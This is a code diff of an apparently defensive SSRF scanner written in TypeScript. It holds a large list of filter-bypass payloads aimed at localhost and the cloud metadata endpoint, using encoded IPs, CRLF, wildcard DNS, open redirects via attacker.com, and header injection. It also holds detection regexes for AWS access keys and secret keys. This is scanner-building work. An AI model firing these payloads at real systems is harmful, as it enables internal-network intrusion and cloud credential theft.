-  { id: 'BYPASS-URL-008', payload: 'http://127.0.0.1%0d%0a.evil.com', category: 'bypass', subcategory: 'crlf-domain', targetHost: '127.0.0.1', description: 'CRLF in domain', severity: 'high', bypassTechnique: 'crlf-injection', expectedBehavior: 'CRLF handling' },
-  { id: 'BYPASS-URL-009', payload: 'http://127。0。0。1', category: 'bypass', subcategory: 'unicode-dots', targetHost: '127.0.0.1', description: 'Unicode dots', severity: 'high', bypassTechnique: 'unicode-normalization', expectedBehavior: 'Normalize to ASCII' },
-  { id: 'BYPASS-URL-010', payload: 'http://１２７．０．０．１', category: 'bypass', subcategory: 'fullwidth-chars', targetHost: '127.0.0.1', description: 'Fullwidth digits', severity: 'high', bypassTechnique: 'unicode-fullwidth', expectedBehavior: 'Width normalization' },
-  { id: 'BYPASS-URL-011', payload: 'http://0x7f.0x0.0x0.0x1', category: 'bypass', subcategory: 'hex-octets', targetHost: '127.0.0.1', description: 'Hex octets', severity: 'high', bypassTechnique: 'hex-octet', expectedBehavior: 'Hex parse' },
-  { id: 'BYPASS-URL-012', payload: 'http://0177.0.0.1', category: 'bypass', subcategory: 'octal-first', targetHost: '127.0.0.1', description: 'Octal first octet', severity: 'high', bypassTechnique: 'octal-octet', expectedBehavior: 'Octal parse' },
-  { id: 'BYPASS-URL-013', payload: 'http://0x7f000001', category: 'bypass', subcategory: 'decimal-hex', targetHost: '127.0.0.1', description: 'Single hex value', severity: 'high', bypassTechnique: 'single-value', expectedBehavior: 'Parse as IP' },
-  { id: 'BYPASS-URL-014', payload: 'http://2130706433', category: 'bypass', subcategory: 'decimal-ip', targetHost: '127.0.0.1', description: 'Decimal IP', severity: 'high', bypassTechnique: 'decimal-ip', expectedBehavior: 'Decimal to IP' },
-  { id: 'BYPASS-URL-015', payload: 'http://0', category: 'bypass', subcategory: 'zero-ip', targetHost: '127.0.0.1', description: 'Zero resolves to 0.0.0.0', severity: 'high', bypassTechnique: 'zero-resolve', expectedBehavior: 'Local bind' },
-  { id: 'BYPASS-URL-016', payload: 'http://0.0.0.0', category: 'bypass', subcategory: 'all-zero', targetHost: '0.0.0.0', description: 'All zeros', severity: 'high', bypassTechnique: 'all-zero', expectedBehavior: 'Any interface' },
-  { id: 'BYPASS-URL-017', payload: 'http://local.dev@127.0.0.1#', category: 'bypass', subcategory: 'auth-fragment', targetHost: '127.0.0.1', description: 'Auth + fragment', severity: 'high', bypassTechnique: 'combined', expectedBehavior: 'Combined bypass' },
-  { id: 'BYPASS-URL-018', payload: 'http://127.0.0.1:.80', category: 'bypass', subcategory: 'colon-port', targetHost: '127.0.0.1', targetPort: 80, description: 'Colon before port', severity: 'high', bypassTechnique: 'port-obfuscation', expectedBehavior: 'Port 80' },
-  { id: 'BYPASS-URL-019', payload: 'http://127.0.0.1 \t :80', category: 'bypass', subcategory: 'whitespace-port', targetHost: '127.0.0.1', targetPort: 80, description: 'Whitespace before port', severity: 'high', bypassTechnique: 'whitespace-port', expectedBehavior: 'Ignore whitespace' },
-  { id: 'BYPASS-URL-020', payload: 'http://127.0.0.1\n:80', category: 'bypass', subcategory: 'newline-port', targetHost: '127.0.0.1', targetPort: 80, description: 'Newline before port', severity: 'high', bypassTechnique: 'newline-port', expectedBehavior: 'Newline ignore' },
-
-  // DNS rebinding simulation payloads
-  { id: 'DNSR-001', payload: 'http://127.0.0.1.nip.io', category: 'dns-rebinding', subcategory: 'nip-io', targetHost: '127.0.0.1', description: 'nip.io wildcard DNS', severity: 'high', bypassTechnique: 'wildcard-dns', expectedBehavior: 'Resolve to 127.0.0.1' },
-  { id: 'DNSR-002', payload: 'http://127.0.0.1.sslip.io', category: 'dns-rebinding', subcategory: 'sslip-io', targetHost: '127.0.0.1', description: 'sslip.io wildcard', severity: 'high', bypassTechnique: 'wildcard-dns', expectedBehavior: 'Resolve to 127.0.0.1' },
-  { id: 'DNSR-003', payload: 'http://127.0.0.1.xip.io', category: 'dns-rebinding', subcategory: 'xip-io', targetHost: '127.0.0.1', description: 'xip.io wildcard', severity: 'high', bypassTechnique: 'wildcard-dns', expectedBehavior: 'Resolve to 127.0.0.1' },
-  { id: 'DNSR-004', payload: 'http://vcap.me', category: 'dns-rebinding', subcategory: 'vcap-me', targetHost: '127.0.0.1', description: 'vcap.me echo', severity: 'medium', bypassTechnique: 'echo-dns', expectedBehavior: 'Echo request IP' },
-  { id: 'DNSR-005', payload: 'http://localtest.me', category: 'dns-rebinding', subcategory: 'localtest-me', targetHost: '127.0.0.1', description: 'localtest.me', severity: 'medium', bypassTechnique: 'echo-dns', expectedBehavior: 'Local test domain' },
-  { id: 'DNSR-006', payload: 'http://169.254.169.254.nip.io', category: 'dns-rebinding', subcategory: 'nip-meta', targetHost: '169.254.169.254', description: 'nip.io AWS meta', severity: 'critical', bypassTechnique: 'wildcard-dns', expectedBehavior: 'AWS metadata' },
-  { id: 'DNSR-007', payload: 'http://169.254.169.254.sslip.io', category: 'dns-rebinding', subcategory: 'sslip-meta', targetHost: '169.254.169.254', description: 'sslip.io AWS meta', severity: 'critical', bypassTechnique: 'wildcard-dns', expectedBehavior: 'AWS metadata' },
-
-  // Redirect-based SSRF
-  { id: 'REDIR-001', payload: 'http://attacker.com/redirect?url=http://127.0.0.1', category: 'redirect', subcategory: 'open-redirect', targetHost: '127.0.0.1', description: 'Open redirect chain', severity: 'critical', bypassTechnique: 'redirect-chain', expectedBehavior: 'Follow redirect' },
-  { id: 'REDIR-002', payload: 'http://attacker.com/302?to=http://127.0.0.1:8080', category: 'redirect', subcategory: '302-redirect', targetHost: '127.0.0.1', targetPort: 8080, description: '302 redirect', severity: 'critical', bypassTechnique: 'redirect-chain', expectedBehavior: 'Follow 302' },
-  { id: 'REDIR-003', payload: 'http://attacker.com/301?loc=http://169.254.169.254', category: 'redirect', subcategory: '301-redirect', targetHost: '169.254.169.254', description: '301 to metadata', severity: 'critical', bypassTechnique: 'redirect-chain', expectedBehavior: 'Follow 301' },
-  { id: 'REDIR-004', payload: 'http://attacker.com?next=http://127.0.0.1', category: 'redirect', subcategory: 'param-redirect', targetHost: '127.0.0.1', description: 'Param-based redirect', severity: 'high', bypassTechnique: 'param-redirect', expectedBehavior: 'Redirect via param' },
+  {
+    id: 'ssrf-redir-001',
+    payload: 'https://example.com/redirect?url=http://127.0.0.1',
+    category: 'redirect',
+    subcategory: 'open-redirect-chain',
+    targetHost: '127.0.0.1',
+    description: 'Open redirect chain to localhost',
+    severity: 'high',
+    bypassTechnique: 'redirect-chain',
+    expectedBehavior: 'Server follows redirect to internal',
+    isBlind: false,
+    contentIndicators: [/127\.0\.0\.1/i, /localhost/i]
+  },
+  {
+    id: 'ssrf-redir-002',
+    payload: 'https://example.com/redirect?url=http://169.254.169.254/latest/meta-data/',
+    category: 'redirect',
+    subcategory: 'open-redirect-aws',
+    targetHost: '169.254.169.254',
+    description: 'Open redirect chain to AWS metadata',
+    severity: 'critical',
+    bypassTechnique: 'redirect-chain',
+    expectedBehavior: 'Cloud metadata via redirect',
+    isBlind: false,
+    contentIndicators: [/ami-/i, /instance-id/i, /iam/i]
+  },
+  {
+    id: 'ssrf-redir-003',
+    payload: 'https://tinyurl.com/ytest',  // Example placeholder
+    category: 'redirect',
+    subcategory: 'url-shortener',
+    targetHost: '',
+    description: 'URL shortener redirect (test if followed)',
+    severity: 'medium',
+    bypassTechnique: 'url-shortener',
+    expectedBehavior: 'Shortener redirects to internal',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-redir-004',
+    payload: 'https://bit.ly/test123',  // Example placeholder
+    category: 'redirect',
+    subcategory: 'url-shortener-bitly',
+    targetHost: '',
+    description: 'Bit.ly shortener redirect',
+    severity: 'medium',
+    bypassTechnique: 'url-shortener',
+    expectedBehavior: 'Bit.ly redirect following',
+    isBlind: false
+  },
 
   // ==========================================================================
-  // HEADER-BASED SSRF
+  // DNS REBINDING INDICATORS
   // ==========================================================================
-  
-  { id: 'HDR-HOST-001', payload: '127.0.0.1', category: 'header-based', subcategory: 'host-header', targetHost: '127.0.0.1', description: 'Host header injection', severity: 'critical', bypassTechnique: 'header-injection', expectedBehavior: 'Virtual host routing' },
-  { id: 'HDR-HOST-002', payload: 'localhost', category: 'header-based', subcategory: 'host-localhost', targetHost: 'localhost', description: 'Host header localhost', severity: 'critical', bypassTechnique: 'header-injection', expectedBehavior: 'Route to localhost' },
-  { id: 'HDR-XFF-001', payload: '127.0.0.1', category: 'header-based', subcategory: 'x-forwarded-for', targetHost: '127.0.0.1', description: 'X-Forwarded-For injection', severity: 'high', bypassTechnique: 'header-injection', expectedBehavior: 'Trust XFF' },
-  { id: 'HDR-XFF-002', payload: 'http://127.0.0.1', category: 'header-based', subcategory: 'xff-url', targetHost: '127.0.0.1', description: 'XFF with URL', severity: 'high', bypassTechnique: 'header-injection', expectedBehavior: 'Parse XFF as URL' },
-  { id: 'HDR-XRH-001', payload: '127.0.0.1', category: 'header-based', subcategory: 'x-real-ip', targetHost: '127.0.0.1', description: 'X-Real-IP injection', severity: 'high', bypassTechnique: 'header-injection', expectedBehavior: 'Trust XRI' },
-  { id: 'HDR-XRH-002', payload: '169.254.169.254', category: 'header-based', subcategory: 'xri-meta', targetHost: '169.254.169.254', description: 'XRI to metadata', severity: 'critical', bypassTechnique: 'header-injection', expectedBehavior: 'Access metadata' },
-  { id: 'HDR-LINK-001', payload: '<http://127.0.0.1>; rel="canonical"', category: 'header-based', subcategory: 'link-header', targetHost: '127.0.0.1', description: 'Link header injection', severity: 'medium', bypassTechnique: 'header-injection', expectedBehavior: 'Fetch link href' },
-  { id: 'HDR-ORIGIN-001', payload: 'http://127.0.0.1', category: 'header-based', subcategory: 'origin-header', targetHost: '127.0.0.1', description: 'Origin header injection', severity: 'medium', bypassTechnique: 'header-injection', expectedBehavior: 'CORS trust origin' },
-  { id: 'HDR-REFERER-001', payload: 'http://127.0.0.1/admin', category: 'header-based', subcategory: 'referer-header', targetHost: '127.0.0.1', description: 'Referer header injection', severity: 'medium', bypassTechnique: 'header-injection', expectedBehavior: 'Follow referer' },
-  { id: 'HDR-CUSTOM-001', payload: 'http://169.254.169.254', category: 'header-based', subcategory: 'custom-url-header', targetHost: '169.254.169.254', description: 'Custom URL header', severity: 'high', bypassTechnique: 'header-injection', expectedBehavior: 'Fetch custom header URL' },
+  {
+    id: 'ssrf-dns-001',
+    payload: 'http://127.0.0.1.nip.io',
+    category: 'dns-rebinding',
+    subcategory: 'nip-io',
+    targetHost: '127.0.0.1',
+    description: 'nip.io wildcard DNS to 127.0.0.1',
+    severity: 'high',
+    bypassTechnique: 'dns-wildcard',
+    expectedBehavior: 'Wildcard DNS resolves to internal',
+    isBlind: false,
+    contentIndicators: [/127\.0\.0\.1/i, /localhost/i]
+  },
+  {
+    id: 'ssrf-dns-002',
+    payload: 'http://localhost.sslip.io',
+    category: 'dns-rebinding',
+    subcategory: 'sslip-io',
+    targetHost: '127.0.0.1',
+    description: 'sslip.io resolves to IP in name',
+    severity: 'high',
+    bypassTechnique: 'dns-wildcard',
+    expectedBehavior: 'IP-as-subdomain bypass',
+    isBlind: false,
+    contentIndicators: [/127\.0\.0\.1/i, /localhost/i]
+  },
+  {
+    id: 'ssrf-dns-003',
+    payload: 'http://169254169254.readthedocs.io',
+    category: 'dns-rebinding',
+    subcategory: 'readthedocs',
+    targetHost: '169.254.169.254',
+    description: 'readthedocs.io IP subdomain',
+    severity: 'high',
+    bypassTechnique: 'dns-wildcard',
+    expectedBehavior: 'Cloud metadata IP via subdomain',
+    isBlind: false,
+    contentIndicators: [/169\.254\.169\.254/i, /meta-data/i]
+  },
+  {
+    id: 'ssrf-dns-004',
+    payload: 'http://localdev.me',
+    category: 'dns-rebinding',
+    subcategory: 'localdev-me',
+    targetHost: '127.0.0.1',
+    description: 'localdev.me always resolves to 127.0.0.1',
+    severity: 'high',
+    bypassTechnique: 'dns-reserved',
+    expectedBehavior: 'Reserved TLD for development',
+    isBlind: false,
+    contentIndicators: [/127\.0\.0\.1/i, /localhost/i]
+  },
+  {
+    id: 'ssrf-dns-005',
+    payload: 'http://vcap.me',
+    category: 'dns-rebinding',
+    subcategory: 'vcap-me',
+    targetHost: '127.0.0.1',
+    description: 'vcap.me resolves to 127.0.0.1',
+    severity: 'high',
+    bypassTechnique: 'dns-reserved',
+    expectedBehavior: 'Cloud Foundry test domain',
+    isBlind: false,
+    contentIndicators: [/127\.0\.0\.1/i, /localhost/i]
+  },
+
+  // ==========================================================================
+  // HEADER-BASED SSRF (X-Forwarded-For, etc.)
+  // ==========================================================================
+  {
+    id: 'ssrf-header-001',
+    payload: 'http://127.0.0.1',
+    category: 'header-based',
+    subcategory: 'url-header',
+    targetHost: '127.0.0.1',
+    description: 'URL parameter with header manipulation',
+    severity: 'high',
+    bypassTechnique: 'header-manipulation',
+    expectedBehavior: 'Backend trusts forwarded header',
+    isBlind: false
+  }
 ];
 
 // ============================================================================
-// SSRF Scanner Class
+// SSRF Scanner Class - Production Implementation
 // ============================================================================
 
 class SSRFScanner {
-  private timeout: number;
+  private timeout: number = 15000;
+  private delayThreshold: number = 5000;
 
-  constructor(timeout: number = 15000) {
-    this.timeout = timeout;
+  constructor() {
+    console.log(`[SSRF Scanner] Initialized with ${SSRF_PAYLOADS.length} payloads`);
   }
 
   /**
-   * Main scan method
+   * Establish baseline response from target
+   * Critical for timing-based detection
    */
-  async scan(request: ScanRequest): Promise<ScanResult> {
-    const startTime = Date.now();
-    const vulnerabilities: Vulnerability[] = [];
-    const internalServicesFound: string[] = [];
-    
-    try {
-      const url = new URL(request.target);
-      const paramsToTest = this.extractParameters(url, request.params);
-      let testedPayloads = 0;
-
-      // Test each parameter
-      for (const param of paramsToTest) {
-        const relevantPayloads = this.selectRelevantPayloads(param.name, request.scanTypes);
-        
-        for (const payload of relevantPayloads) {
-          testedPayloads++;
-          
-          try {
-            const result = await this.testParameter(url, param, payload, request);
-            if (result) {
-              vulnerabilities.push(result);
-              if (result.targetAccessed && !internalServicesFound.includes(result.targetAccessed)) {
-                internalServicesFound.push(result.targetAccessed);
-              }
-              
-              if (result.severity === 'critical' && result.confidence > 0.85) {
-                break;
-              }
-            }
-          } catch (error) {
-            continue;
-          }
-        }
-      }
-
-      // Test header-based SSRF
-      const headerResults = await this.testHeaders(url, request);
-      vulnerabilities.push(...headerResults);
-
-      return {
-        success: true,
-        target: request.target,
-        timestamp: new Date().toISOString(),
-        duration: Date.now() - startTime,
-        vulnerabilities,
-        summary: this.calculateSummary(vulnerabilities),
-        scannedParameters: paramsToTest.length,
-        testedPayloads,
-        internalServicesFound
-      };
-    } catch (error) {
-      return {
-        success: false,
-        target: request.target,
-        timestamp: new Date().toISOString(),
-        duration: Date.now() - startTime,
-        vulnerabilities: [],
-        summary: { totalVulns: 0, critical: 0, high: 0, medium: 0, low: 0, info: 0 },
-        scannedParameters: 0,
-        testedPayloads: 0,
-        internalServicesFound: [],
-        error: error instanceof Error ? error.message : 'Unknown error'
-      };
-    }
-  }
-
-  /**
-   * Extract parameters from URL
-   */
-  private extractParameters(
-    url: URL,
-    customParams?: Record<string, string>
-  ): Array<{ name: string; value: string }> {
-    const params: Array<{ name: string; value: string }> = [];
-    
-    url.searchParams.forEach((value, name) => {
-      params.push({ name, value });
-    });
-    
-    if (customParams) {
-      Object.entries(customParams).forEach(([name, value]) => {
-        params.push({ name, value });
-      });
-    }
-    
-    return params;
-  }
-
-  /**
-   * Select relevant payloads based on scan types
-   */
-  private selectRelevantPayloads(
-    paramName: string,
-    scanTypes?: string[]
-  ): SsrfPayload[] {
-    let payloads = SSRF_PAYLOADS;
-    
-    if (scanTypes && scanTypes.length > 0) {
-      payloads = payloads.filter(p =>
-        scanTypes.includes(p.category) ||
-        scanTypes.some(t => p.category.includes(t))
-      );
-    }
-    
-    // Prioritize critical and high severity
-    payloads.sort((a, b) => {
-      const severityOrder = { critical: 0, high: 1, medium: 2, low: 3, info: 4 };
-      return (severityOrder[a.severity] || 5) - (severityOrder[b.severity] || 5);
-    });
-    
-    return payloads.slice(0, 100);
-  }
-
-  /**
-   * Test parameter with payload
-   */
-  private async testParameter(
-    url: URL,
-    param: { name: string; value: string },
-    payload: SsrfPayload,
-    request: ScanRequest
-  ): Promise<Vulnerability | null> {
-    const testUrl = new URL(url.toString());
-    testUrl.searchParams.set(param.name, payload.payload);
-    
-    const response = await this.sendRequest(testUrl.toString(), request.method || 'GET');
-    const analysis = this.analyzeResponse(response, payload);
-    
-    if (analysis.isVulnerable) {
-      return {
-        id: `ssrf-${Date.now()}-${Math.random().toString(36).substr(2, 9)}`,
-        type: 'ssrf',
-        subtype: payload.category,
-        parameter: param.name,
-        payload: payload.payload,
-        evidence: analysis.evidence,
-        confidence: analysis.confidence,
-        severity: payload.severity,
-        targetAccessed: payload.targetHost,
-        remediation: this.getRemediation(payload.category),
-        requestUrl: testUrl.toString(),
-        responseSnippet: response.body?.substring(0, 500) || ''
-      };
-    }
-    
-    return null;
-  }
-
-  /**
-   * Test header-based SSRF
-   */
-  private async testHeaders(
-    url: URL,
-    request: ScanRequest
-  ): Promise<Vulnerability[]> {
-    const vulns: Vulnerability[] = [];
-    const headerPayloads = SSRF_PAYLOADS.filter(p => p.category === 'header-based');
-    
-    const headerTests = [
-      { name: 'Host', payloads: headerPayloads.filter(p => p.subcategory.includes('host')) },
-      { name: 'X-Forwarded-For', payloads: headerPayloads.filter(p => p.subcategory.includes('xff')) },
-      { name: 'X-Real-IP', payloads: headerPayloads.filter(p => p.subcategory.includes('xri')) },
-      { name: 'Referer', payloads: headerPayloads.filter(p => p.subcategory.includes('referer')).slice(0, 2) },
-    ];
-    
-    for (const test of headerTests) {
-      for (const payload of test.payloads.slice(0, 3)) {
-        try {
-          const response = await this.sendRequest(
-            url.toString(),
-            'GET',
-            { [test.name]: payload.payload }
-          );
-          
-          // Check for signs of SSRF success
-          const body = response.body || '';
-          if (this.hasInternalContent(body)) {
-            vulns.push({
-              id: `ssrf-hdr-${Date.now()}-${Math.random().toString(36).substr(2, 9)}`,
-              type: 'ssrf_header',
-              subtype: 'header_injection',
-              parameter: test.name,
-              payload: payload.payload,
-              evidence: 'Possible internal content accessed via header',
-              confidence: 0.65,
-              severity: payload.severity,
-              targetAccessed: payload.targetHost,
-              remediation: 'Do not trust client-supplied headers for routing decisions.',
-              requestUrl: url.toString(),
-              responseSnippet: body.substring(0, 500)
-            });
-          }
-        } catch (error) {
-          continue;
-        }
-      }
-    }
-    
-    return vulns;
-  }
-
-  /**
-   * Send HTTP request
-   */
-  private async sendRequest(
-    url: string,
+  private async establishBaseline(
+    targetUrl: string,
     method: string = 'GET',
     customHeaders?: Record<string, string>
-  ): Promise<{ status: number; headers: Headers; body?: string; timeMs: number }> {
-    const controller = new AbortController();
-    const timeoutId = setTimeout(() => controller.abort(), this.timeout);
+  ): Promise<BaselineResult> {
     const startTime = Date.now();
     
     try {
+      const controller = new AbortController();
+      const timeoutId = setTimeout(() => controller.abort(), this.timeout);
+      
       const headers: Record<string, string> = {
         'Accept': '*/*',
-        'User-Agent': 'SecurityAudit/1.0 SSRF-Scanner',
+        'User-Agent': 'SecurityAudit/1.0 SSRF-Baseline',
         ...customHeaders
       };
-      
-      const response = await fetch(url, {
+
+      const response = await fetch(targetUrl, {
         method,
         headers,
         signal: controller.signal,
         redirect: 'follow'
       });
-      
+
       const body = await response.text();
+      const responseTime = Date.now() - startTime;
       clearTimeout(timeoutId);
-      
+
       return {
-        status: response.status,
-        headers: response.headers,
-        body,
-        timeMs: Date.now() - startTime
+        statusCode: response.status,
+        responseTimeMs: responseTime,
+        bodyLength: body.length,
+        bodyHash: this.simpleHash(body),
+        headers: Object.fromEntries(response.headers.entries())
       };
     } catch (error) {
-      clearTimeout(timeoutId);
-      throw error;
+      return {
+        statusCode: 0,
+        responseTimeMs: Date.now() - startTime,
+        bodyLength: 0,
+        bodyHash: 'error',
+        headers: {}
+      };
     }
   }
 
   /**
-   * Analyze response for SSRF indicators
+   * Simple hash function for body comparison
    */
-  private analyzeResponse(
-    response: { status: number; headers: Headers; body?: string; timeMs: number },
-    payload: SsrfPayload
-  ): { isVulnerable: boolean; evidence: string; confidence: number } {
-    const body = response.body || '';
+  private simpleHash(str: string): string {
+    let hash = 0;
+    for (let i = 0; i < Math.min(str.length, 1000); i++) {
+      const char = str.charCodeAt(i);
+      hash = ((hash << 5) - hash) + char;
+      hash = hash & hash;
+    }
+    return hash.toString(16);
+  }
+
+  /**
+   * Execute single SSRF test with real HTTP request
+   */
+  private async executeSSRFTest(
+    targetUrl: string,
+    paramName: string,
+    paramValue: string,
+    payload: SsrfTestPayload,
+    method: string = 'GET',
+    customHeaders?: Record<string, string>,
+    baseline?: BaselineResult
+  ): Promise<SSRFTestResult> {
+    const testStartTime = Date.now();
     
-    // Check for cloud metadata patterns
+    try {
+      // Construct test URL with payload injected
+      const url = new URL(targetUrl);
+      
+      // For header-based tests, we modify headers instead of params
+      if (payload.category === 'header-based') {
+        // Will be handled separately
+      } else {
+        // Inject payload into parameter
+        url.searchParams.set(paramName, payload.payload);
+      }
+
+      const testUrl = url.toString();
+      const controller = new AbortController();
+      
+      // Set timeout based on whether this is a blind test
+      const testTimeout = payload.isBlind 
+        ? (payload.expectedDelayMs || 5000) + 5000 
+        : this.timeout;
+      
+      const timeoutId = setTimeout(() => controller.abort(), testTimeout);
+
+      const headers: Record<string, string> = {
+        'Accept': '*/*',
+        'User-Agent': 'SecurityAudit/1.0 SSRF-Test',
+        ...customHeaders
+      };
+
+      // Add SSRF-related headers for header-based tests
+      if (payload.category === 'header-based') {
+        headers['X-Forwarded-Host'] = '127.0.0.1';
+        headers['X-Forwarded-For'] = '127.0.0.1';
+        headers['X-Original-URL'] = payload.payload;
+        headers['X-Rewrite-URL'] = payload.payload;
+      }
+
+      const response = await fetch(testUrl, {
+        method,
+        headers,
+        signal: controller.signal,
+        redirect: 'manual' // Don't auto-follow redirects - we want to see them
+      });
+
+      const body = await response.text();
+      const responseTime = Date.now() - testStartTime;
+      clearTimeout(timeoutId);
+
+      // Get redirect location if present
+      const redirectUrl = response.headers.get('location') || undefined;
+
+      const result: SSRFTestResult = {
+        payloadId: payload.id,
+        payload: payload.payload,
+        url: testUrl,
+        statusCode: response.status,
+        responseTimeMs: responseTime,
+        bodyLength: body.length,
+        bodySnippet: body.substring(0, 1000),
+        headers: Object.fromEntries(response.headers.entries()),
+        redirectUrl,
+        isVulnerable: false,
+        confidence: 0,
+        evidence: '',
+        detectionMethod: 'content'
+      };
+
+      // Run detection analysis
+      const detection = this.analyzeSSRFResponse(result, payload, baseline);
+      
+      return {
+        ...result,
+        ...detection
+      };
+
+    } catch (error) {
+      const responseTime = Date.now() - testStartTime;
+      const errorMessage = error instanceof Error ? error.message : 'Unknown error';
+      
+      // Error itself can be an indicator (connection refused = port exists but closed)
+      const result: SSRFTestResult = {
+        payloadId: payload.id,
+        payload: payload.payload,
+        url: targetUrl,
+        statusCode: 0,
+        responseTimeMs: responseTime,
+        bodyLength: 0,
+        bodySnippet: '',
+        headers: {},
+        error: errorMessage,
+        isVulnerable: false,
+        confidence: 0,
+        evidence: '',
+        detectionMethod: 'error-message'
+      };
+
+      // Analyze error for vulnerability indicators
+      const errorDetection = this.analyzeErrorForSSRF(error, payload, responseTime, baseline);
+      
+      return {
+        ...result,
+        ...errorDetection
+      };
+    }
+  }
+
+  /**
+   * Analyze response for SSRF vulnerability indicators
+   */
+  private analyzeSSRFResponse(
+    result: SSRFTestResult,
+    payload: SsrfTestPayload,
+    baseline?: BaselineResult
+  ): { isVulnerable: boolean; confidence: number; evidence: string; detectionMethod: SSRFTestResult['detectionMethod'] } {
+    
+    const body = result.bodySnippet;
+    
+    // ========================================================================
+    // 1. CLOUD METADATA DETECTION (Highest Priority)
+    // ========================================================================
+    if (payload.category === 'cloud-metadata') {
+      const cloudDetection = this.detectCloudMetadata(body, payload);
+      if (cloudDetection.detected) {
+        return {
+          isVulnerable: true,
+          confidence: cloudDetection.confidence,
+          evidence: cloudDetection.evidence,
+          detectionMethod: 'content'
+        };
+      }
+    }
+
+    // ========================================================================
+    // 2. FILE CONTENT DETECTION (Protocol Smuggling)
+    // ========================================================================
+    if (payload.category === 'protocol-smuggling' && payload.subcategory.includes('file')) {
+      const fileDetection = this.detectFileContent(body);
+      if (fileDetection.detected) {
+        return {
+          isVulnerable: true,
+          confidence: fileDetection.confidence,
+          evidence: fileDetection.evidence,
+          detectionMethod: 'content'
+        };
+      }
+    }
+
+    // ========================================================================
+    // 3. SERVICE FINGERPRINT DETECTION
+    // ========================================================================
+    if (payload.category === 'internal-services') {
+      const serviceDetection = this.detectServiceFingerprint(body, payload.targetPort);
+      if (serviceDetection.detected) {
+        return {
+          isVulnerable: true,
+          confidence: serviceDetection.confidence,
+          evidence: serviceDetection.evidence,
+          detectionMethod: 'content'
+        };
+      }
+    }
+
+    // ========================================================================
+    // 4. REDIRECT DETECTION
+    // ========================================================================
+    if ([301, 302, 303, 307, 308].includes(result.statusCode)) {
+      const redirectDetection = this.detectMaliciousRedirect(result.redirectUrl || '');
+      if (redirectDetection.detected) {
+        return {
+          isVulnerable: true,
+          confidence: redirectDetection.confidence,
+          evidence: redirectDetection.evidence,
+          detectionMethod: 'redirect'
+        };
+      }
+    }
+
+    // ========================================================================
+    // 5. TIMING-BASED BLIND DETECTION
+    // ========================================================================
+    if (payload.isBlind && baseline) {
+      const timeDiff = result.responseTimeMs - baseline.responseTimeMs;
+      const expectedDelay = payload.expectedDelayMs || 5000;
+      
+      // If response took significantly longer than baseline
+      if (timeDiff > expectedDelay * 0.5) {
+        return {
+          isVulnerable: true,
+          confidence: Math.min(0.85, (timeDiff / expectedDelay) * 0.7),
+          evidence: `Timing anomaly: ${result.responseTimeMs}ms vs ${baseline.responseTimeMs}ms baseline (+${timeDiff}ms)`,
+          detectionMethod: 'timing'
+        };
+      }
+      
+      // Fast response might indicate successful internal connection
+      if (result.responseTimeMs < 200 && result.statusCode !== 404 && result.statusCode !== 503) {
+        return {
+          isVulnerable: true,
+          confidence: 0.55,
+          evidence: `Fast response (${result.responseTimeMs}ms) suggests local/internal connection`,
+          detectionMethod: 'timing'
+        };
+      }
+    }
+
+    // Also check timing without baseline for obvious delays
+    if (payload.isBlind && !baseline && result.responseTimeMs > (payload.expectedDelayMs || 5000) * 0.7) {
+      return {
+        isVulnerable: true,
+        confidence: 0.65,
+        evidence: `Slow response (${result.responseTimeMs}ms) indicates possible internal connection attempt`,
+        detectionMethod: 'timing'
+      };
+    }
+
+    // ========================================================================
+    // 6. CONTENT INDICATOR MATCHING
+    // ========================================================================
+    if (payload.contentIndicators && payload.contentIndicators.length > 0) {
+      for (const pattern of payload.contentIndicators) {
+        if (pattern.test(body)) {
+          const match = body.match(pattern)?.[0]?.substring(0, 100) || '';
+          return {
+            isVulnerable: true,
+            confidence: 0.88,
+            evidence: `Content pattern matched: ${match}`,
+            detectionMethod: 'content'
+          };
+        }
+      }
+    }
+
+    // ========================================================================
+    // 7. STATUS CODE ANALYSIS
+    // ========================================================================
+    if (result.statusCode === 200 && body.length > 100) {
+      // Successful response to sensitive target
+      const hasContent = body.toLowerCase().includes('error') === false;
+      const hasInternalContent = this.hasInternalContent(body);
+      
+      if (hasContent && hasInternalContent) {
+        return {
+          isVulnerable: true,
+          confidence: 0.72,
+          evidence: `Successful 200 OK with ${body.length} bytes containing internal indicators`,
+          detectionMethod: 'status'
+        };
+      }
+      
+      if (hasContent && payload.severity === 'critical') {
+        return {
+          isVulnerable: true,
+          confidence: 0.58,
+          evidence: `Successful response (${body.length} bytes) to critical target`,
+          detectionMethod: 'status'
+        };
+      }
+    }
+
+    // Connection refused (port exists but service not listening) can indicate internal reachability
+    if (result.bodySnippet.includes('Connection refused') || 
+        result.bodySnippet.includes('ECONNREFUSED')) {
+      return {
+        isVulnerable: true,
+        confidence: 0.62,
+        evidence: 'Connection refused indicates internal network reachability',
+        detectionMethod: 'error-message'
+      };
+    }
+
+    return { isVulnerable: false, confidence: 0, evidence: '', detectionMethod: 'content' };
+  }
+
+  /**
+   * Detect cloud metadata in response body
+   */
+  private detectCloudMetadata(
+    body: string,
+    payload: SsrfTestPayload
+  ): { detected: boolean; confidence: number; evidence: string } {
+    
+    // AWS Metadata Patterns
     const awsPatterns = [
-      /ami-\w+/i,
-      /i-[a-f0-9]+/i,
-      /AIDAPFN[A-Z0-9]*/i,
-      /ASIA[A-Z0-9]{16}/i,
-      /"availabilityZone"/i,
-      /"instanceId"/i,
-      /"privateIp"/i,
-      /"code"/i,
-      /"lastUpdated"/i,
-      /"region"/i,
+      { pattern: /ami-[a-f0-9]+/i, desc: 'AMI ID' },
+      { pattern: /i-[a-f0-9]{8,}/i, desc: 'Instance ID' },
+      { pattern: /AIDAPFN[A-Z0-9]*/i, desc: 'AWS Profile' },
+      { pattern: /ASIA[A-Z0-9]{16}/i, desc: 'AWS Access Key' },
+      { pattern: /"availabilityZone"\s*:\s*"[^"]+"/i, desc: 'Availability Zone' },
+      { pattern: /"instanceId"\s*:\s*"[^"]+"/i, desc: 'Instance ID field' },
+      { pattern: /"privateIp"\s*:\s*"[^"]+"/i, desc: 'Private IP field' },
+      { pattern: /"region"\s*:\s*"[^"]+"/i, desc: 'Region field' },
+      { pattern: /"code"\s*:\s*"Success"/i, desc: 'Success code' },
+      { pattern: /"lastUpdated"\s*:\s*"[^"]+"/i, desc: 'Last updated' },
+      { pattern: /"type"\s*:\s*"AWS-HMAC"/i, desc: 'HMAC type' },
+      { pattern: /"accessKeyId"\s*:\s*"ASI[A-Z0-9]+"/i, desc: 'Access Key ID' },
+      { pattern: /"secretAccessKey"\s*:\s*"[^"]{20,}"/i, desc: 'Secret Access Key' },
